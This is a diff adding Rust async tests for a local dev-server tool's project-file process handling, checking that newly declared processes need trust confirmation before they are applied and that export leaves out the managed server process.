+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        for text in [seed, migrate] {
+            let file = ProjectFile::from_toml(text).unwrap();
+            ok(handle_mutation(
+                Request::AddSiteProcess {
+                    site: "acme".into(),
+                    process: crate::site_processes::spec_of(file.processes.first().unwrap()),
+                },
+                &state,
+            )
+            .await);
+        }
+        std::fs::write(dir.join(PROJECT_FILE_NAME), format!("{migrate}\n{seed}")).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["migrate", "seed"]);
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn an_unconfirmed_new_process_blocks_the_reorder() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(""));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let file = ProjectFile::from_toml(seed).unwrap();
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: crate::site_processes::spec_of(file.processes.first().unwrap()),
+            },
+            &state,
+        )
+        .await);
+        std::fs::write(dir.join(PROJECT_FILE_NAME), format!("{migrate}\n{seed}")).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["seed"]);
+    }
+
+    #[tokio::test]
+    async fn processes_the_site_already_runs_need_no_confirmation() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+
+        let file = ProjectFile::from_toml(WITH_PROCESSES).unwrap();
+        let spec = crate::site_processes::spec_of(file.processes.first().unwrap());
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: spec,
+            },
+            &state,
+        )
+        .await);
+
+        let (_, digest, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(digest.is_some());
+        assert!(trusted);
+
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+        assert_eq!(
+            linked_entry(&state, "acme").await.unwrap().project_trust,
+            None
+        );
+    }
+
+    #[tokio::test]
+    async fn a_partly_matching_block_still_needs_confirmation() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let two = format!("{WITH_PROCESSES}\n[[processes]]\nname = \"queue\"\ncommand = \"php artisan queue:work\"\n");
+        let dir = project(tmp.path(), "acme", Some(&two));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let file = ProjectFile::from_toml(&two).unwrap();
+        let spec = crate::site_processes::spec_of(file.processes.first().unwrap());
+        ok(handle_mutation(
+            Request::AddSiteProcess {
+                site: "acme".into(),
+                process: spec,
+            },
+            &state,
+        )
+        .await);
+
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.get("queue").is_none());
+    }
+
+    #[tokio::test]
+    async fn a_parked_site_stores_its_trust_under_the_docroot() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let parent = tmp.path().join("Sites");
+        let dir = project(&parent, "shop", Some(WITH_PROCESSES));
+        ok(handle_mutation(Request::Park { path: parent }, &state).await);
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let (job, log, _) = apply_trusting(&state, &dir, digest.clone()).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        let site = site_of(&state, "shop").await;
+        let key = site.document_root().to_string_lossy().into_owned();
+        let cfg = state.config.lock().await;
+        let entry = cfg.site_processes.parked.get(&key).unwrap();
+        assert_eq!(entry.project_trust, digest);
+        assert!(entry.set.get("vite").is_some());
+        assert!(cfg.site_processes.linked.is_empty());
+    }
+
+    #[tokio::test]
+    async fn export_leaves_out_the_managed_laravel_rust_process() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", None);
+        link_site(&state, "acme", &dir).await;
+        let spec = |name: &str, command: &str| yerd_ipc::SiteProcessSpec {
+            name: name.into(),
+            command: command.into(),
+            cwd: None,
+            kind: yerd_core::site_process::ProcessKind::Daemon,
+            mode: yerd_core::site_process::ProcessMode::OnRequest,
+            readiness: None,
+            stop_signal: yerd_core::site_process::StopSignal::Term,
+            stop_grace_secs: None,
+        };
+        for process in [
+            spec(
+                yerd_core::laravel_rust::SERVER_PROCESS,
+                "SERVER_HOST=127.0.0.1 SERVER_PORT=8100 npm run dev",
+            ),
+            spec("queue", "cargo run --bin worker"),
+        ] {
+            ok(handle_mutation(
+                Request::AddSiteProcess {
+                    site: "acme".into(),
+                    process,
+                },
+                &state,
+            )
+            .await);
+        }
+        let (_, _, _, contents) = contents_of(export("acme", &state).await);
+        assert!(!contents.contains("SERVER_PORT"), "{contents}");
+        assert!(!contents.contains("laravel-rust"), "{contents}");
+        assert!(!contents.contains("[[processes]]"), "{contents}");
+    }
+
+    #[tokio::test]
+    async fn export_keeps_the_files_processes() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", None);
+        link_site(&state, "acme", &dir).await;
+        std::fs::write(dir.join(PROJECT_FILE_NAME), WITH_PROCESSES).unwrap();
+        let (commands, digest, trusted) = trust_of(export("acme", &state).await);
+        assert_eq!(commands, vec!["npm run dev".to_owned()]);
+        assert!(digest.is_some());
+        assert!(!trusted);
+        let written = ProjectFile::load(&dir.join(PROJECT_FILE_NAME))
+            .unwrap()
+            .unwrap();
+        assert_eq!(written.idle_timeout, Some(30));
+        assert_eq!(written.processes.len(), 1);
+    }
+
+    #[test]
+    fn labelled_lines_keep_the_status_prefix_first() {
+        let warning = labelled(Some("acme"), WARNING_PREFIX, "text");
+        assert_eq!(warning, "warning: acme: text");
+        assert!(warning.starts_with(WARNING_PREFIX));
+        let failed = labelled(Some("acme"), FAILED_PREFIX, "text");
+        assert!(failed.starts_with(FAILED_PREFIX));
+        assert_eq!(labelled(Some("acme"), "", "Applied: x"), "acme: Applied: x");
+        assert_eq!(labelled(None, WARNING_PREFIX, "text"), "warning: text");
+        assert_eq!(labelled(None, "", "text"), "text");
+    }
+
+    #[tokio::test]
+    async fn a_busy_name_is_fatal_without_finishing_the_job() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some("name = \"acme\"\n"));
+        let prepared = prepare(&dir, None, None, &state).await.ok().unwrap();
+        assert!(reserve_all(&state, &["acme".to_owned()]).await);
+        let (job_id, cancel_rx) = state.jobs.create().await;
+        let dl = UrlDl::default();
+        let outcome = apply_in_job(&job_id, prepared, &state, &dl, &cancel_rx, Some("acme")).await;
+        assert!(matches!(outcome, Outcome::Fatal(_)));
+        let Response::JobProgress { state: job, .. } = state.jobs.poll(&job_id, 0).await else {
+            panic!("expected JobProgress");
+        };
+        assert_eq!(job, JobState::Running);
     }
 }
